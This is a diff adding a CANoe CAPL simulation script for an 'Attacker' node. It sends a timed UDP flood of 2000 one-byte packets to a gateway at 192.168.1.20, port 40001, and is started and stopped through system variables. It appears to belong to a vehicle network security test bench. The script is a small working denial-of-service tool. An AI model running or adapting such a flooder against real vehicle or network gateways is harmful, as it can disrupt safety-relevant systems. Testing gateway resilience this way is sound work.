@@ -1,0 +1,108 @@
+/*@!Encoding:1252*/
+
+variables
+{
+  UdpSocket gSocket;
+  char gRxBuffer[1500];
+
+  const long kFloodCount = 2000;
+  const dword kSendIntervalMs = 5;
+  const dword kGatewayPort = 40001;
+
+  msTimer tSend;
+  long gSentCount = 0;
+  int gFlooding = 0;
+
+  msTimer tResetStart;
+  msTimer tResetStop;
+}
+
+on start
+{
+  gSocket = UdpSocket::Open(0, 0);
+
+  if (IpGetLastError() != 0)
+  {
+    write("Attacker: UdpSocket::Open failed with result %d", IpGetLastError());
+  }
+
+  @sysvar::Vehicle::FloodPacketsSent = 0;
+}
+
+on preStop
+{
+  gSocket.Close();
+  cancelTimer(tSend);
+  cancelTimer(tResetStart);
+  cancelTimer(tResetStop);
+}
+
+void StopFlooding()
+{
+  gFlooding = 0;
+  cancelTimer(tSend);
+  write("Attacker: flood stopped, %d of %d packets sent", gSentCount, kFloodCount);
+}
+
+on sysvar_update sysvar::Vehicle::StartFlood
+{
+  if (@this == 0)
+  {
+    return;
+  }
+
+  write("Attacker: starting UDP flood, %d packets to port %d over ~%d ms", kFloodCount, kGatewayPort, kFloodCount * kSendIntervalMs);
+
+  gSentCount = 0;
+  gFlooding = 1;
+  @sysvar::Vehicle::FloodPacketsSent = 0;
+
+  setTimer(tSend, kSendIntervalMs);
+  setTimer(tResetStart, 1);
+}
+
+on timer tResetStart
+{
+  @sysvar::Vehicle::StartFlood = 0;
+}
+
+on sysvar_update sysvar::Vehicle::StopFlood
+{
+  if (@this == 0)
+  {
+    return;
+  }
+
+  if (gFlooding == 1)
+  {
+    StopFlooding();
+  }
+
+  setTimer(tResetStop, 1);
+}
+
+on timer tResetStop
+{
+  @sysvar::Vehicle::StopFlood = 0;
+}
+
+on timer tSend
+{
+  char payload[1];
+
+  payload[0] = gSentCount & 0xFF;
+  gSocket.SendTo(IpGetAddressAsNumber("192.168.1.20"), kGatewayPort, payload, 1);
+  gSentCount++;
+
+  @sysvar::Vehicle::FloodPacketsSent = gSentCount;
+
+  if (gSentCount < kFloodCount)
+  {
+    setTimer(tSend, kSendIntervalMs);
+  }
+  else
+  {
+    write("Attacker: flood finished, %d packets sent", gSentCount);
+    gFlooding = 0;
+  }
+}
